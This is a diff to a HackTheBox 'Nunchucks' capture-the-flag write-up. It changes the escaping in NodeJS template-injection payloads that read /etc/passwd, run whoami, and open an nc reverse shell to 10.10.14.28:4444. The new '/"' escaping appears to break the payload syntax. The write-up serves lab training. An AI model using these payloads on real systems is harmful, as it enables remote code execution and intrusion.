@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Nunchucks HackTheBox Easy Linux machine writeup covering NodeJS SSTI (Server
   Side Template Injection) and AppArmor Profile Bypass (privilege escalation),
@@ -121,7 +121,7 @@ We use the following payload to display the content of `/etc/passwd`:
 
 {% code overflow="wrap" %}
 ```python
-{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('tail /etc/passwd')\"))}}
+{{range.constructor(/"return global.process.mainModule.require('child_process').execSync('tail /etc/passwd')/"))}}
 ```
 {% endcode %}
 
@@ -131,7 +131,7 @@ We use the following payload to display the content of `/etc/passwd`:
 
 {% code overflow="wrap" %}
 ```python
-{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('whoami')\")()}}
+{{range.constructor(/"return global.process.mainModule.require('child_process').execSync('whoami')/")()}}
 ```
 {% endcode %}
 
@@ -151,7 +151,7 @@ Envoi du payload de reverse shell :
 
 {% code overflow="wrap" %}
 ```python
-{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.28 4444 >/tmp/f')\")()}}
+{{range.constructor(/"return global.process.mainModule.require('child_process').execSync('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.28 4444 >/tmp/f')/")()}}
 ```
 {% endcode %}
 
